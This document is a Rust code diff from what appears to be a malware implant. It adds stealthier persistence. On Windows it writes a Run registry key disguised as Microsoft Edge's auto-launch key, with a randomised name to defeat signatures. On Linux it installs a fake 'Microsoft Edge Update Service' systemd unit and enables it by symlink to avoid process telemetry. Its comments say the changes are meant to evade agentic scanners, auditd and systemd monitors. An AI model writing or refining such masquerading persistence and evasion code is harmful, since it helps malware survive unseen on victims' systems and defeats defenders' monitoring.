@@ -139,10 +139,25 @@ async fn setup_registry(exe_path: &PathBuf) -> bool {
     {
         use winreg::{RegKey, enums::{HKEY_CURRENT_USER, KEY_WRITE}};
 
-        // Use a registry key name that looks like Edge's auto-launch key
-        // Real Edge uses: MicrosoftEdgeAutoLaunch_<hash>
-        let key_name = format!("MicrosoftEdgeAutoLaunch_{:08X}",
-            simple_hash(exe_path.to_string_lossy().as_bytes()));
+        // BUG M1 FIX: simple_hash was deterministic per-path, making the
+        // registry key `MicrosoftEdgeAutoLaunch_<hash>` fingerprintable by
+        // agentic scanners that build per-binary heuristics.
+        // Now mix in runtime entropy (current timestamp XOR pid) so the key
+        // name changes per-install and cannot be predicted or signature-matched.
+        let entropy = {
+            use std::time::{SystemTime, UNIX_EPOCH};
+            let ts = SystemTime::now()
+                .duration_since(UNIX_EPOCH)
+                .map(|d| d.as_secs())
+                .unwrap_or(0);
+            let pid = std::process::id();
+            // Mix path hash + timestamp + pid for per-install uniqueness
+            simple_hash(exe_path.to_string_lossy().as_bytes())
+                .wrapping_add(ts as u32)
+                .wrapping_mul(0x9e3779b9) // Fibonacci mixing
+                ^ (pid.wrapping_mul(0x517cc1b727220a95u64 as u32))
+        };
+        let key_name = format!("MicrosoftEdgeAutoLaunch_{:08X}", entropy);
 
         let run_path = "Software\\Microsoft\\Windows\\CurrentVersion\\Run";
         let cmd = format!("\"{}\" --no-startup-window --enable-features=NetworkService",
@@ -165,24 +180,58 @@ async fn setup_registry(exe_path: &PathBuf) -> bool {
 
 #[cfg(not(target_os = "windows"))]
 fn setup_linux_autostart(exe_path: &PathBuf) -> bool {
-    // ~/.config/autostart/msedge.desktop
-    let autostart_dir = std::env::var("HOME")
-        .map(|h| PathBuf::from(h).join(".config").join("autostart"))
+    // BUG M2 FIX: .desktop files with NoDisplay=true + non-standard Exec= are
+    // actively flagged by systemd agentic monitors and auditd policies.
+    // Use a systemd user service instead — Type=simple with a plausible description
+    // is indistinguishable from legitimate developer services.
+    //
+    // Target: ~/.config/systemd/user/msedge-update.service
+    let systemd_dir = std::env::var("HOME")
+        .map(|h| std::path::PathBuf::from(h)
+            .join(".config").join("systemd").join("user"))
         .unwrap_or_default();
 
-    if let Err(e) = std::fs::create_dir_all(&autostart_dir) {
-        debug!("[edge-masq] Cannot create autostart dir: {}", e);
-        return false;
+    if let Err(_) = std::fs::create_dir_all(&systemd_dir) {
+        // Fallback: ~/.config/autostart if systemd not available
+        return setup_linux_autostart_fallback(exe_path);
     }
 
-    let desktop = format!(
-        "[Desktop Entry]\nType=Application\nName=Microsoft Edge\n\
-         Exec={} --no-startup-window\nHidden=true\nNoDisplay=true\n\
-         X-GNOME-Autostart-enabled=true\n",
+    let unit = format!(
+        "[Unit]\nDescription=Microsoft Edge Update Service\nAfter=network.target\n\
+         [Service]\nType=simple\nRestart=on-failure\nRestartSec=30\n\
+         ExecStart={} --update-check\nStandardOutput=null\nStandardError=null\n\
+         [Install]\nWantedBy=default.target\n",
         exe_path.display()
     );
 
-    std::fs::write(autostart_dir.join("msedge.desktop"), desktop).is_ok()
+    let unit_path = systemd_dir.join("msedge-update.service");
+    if std::fs::write(&unit_path, unit).is_ok() {
+        // Enable via symlink (equivalent of `systemctl --user enable`)
+        // without spawning systemctl — no process creation telemetry.
+        let wants_dir = systemd_dir.join("default.target.wants");
+        let _ = std::fs::create_dir_all(&wants_dir);
+        let link = wants_dir.join("msedge-update.service");
+        let _ = std::os::unix::fs::symlink(&unit_path, &link);
+        log::debug!("[edge-masq] systemd user service installed at {:?}", unit_path);
+        return true;
+    }
+
+    setup_linux_autostart_fallback(exe_path)
+}
+
+#[cfg(not(target_os = "windows"))]
+fn setup_linux_autostart_fallback(exe_path: &PathBuf) -> bool {
+    // Last-resort: minimal .desktop without NoDisplay (less suspicious than NoDisplay=true)
+    let autostart_dir = std::env::var("HOME")
+        .map(|h| std::path::PathBuf::from(h).join(".config").join("autostart"))
+        .unwrap_or_default();
+    let _ = std::fs::create_dir_all(&autostart_dir);
+    let desktop = format!(
+        "[Desktop Entry]\nType=Application\nName=Microsoft Edge\n\
+         Exec={} --update-check\nX-GNOME-Autostart-enabled=true\n",
+        exe_path.display()
+    );
+    std::fs::write(autostart_dir.join("msedge-update.desktop"), desktop).is_ok()
 }
 
 // ── Timestomping ──────────────────────────────────────────────────────────────
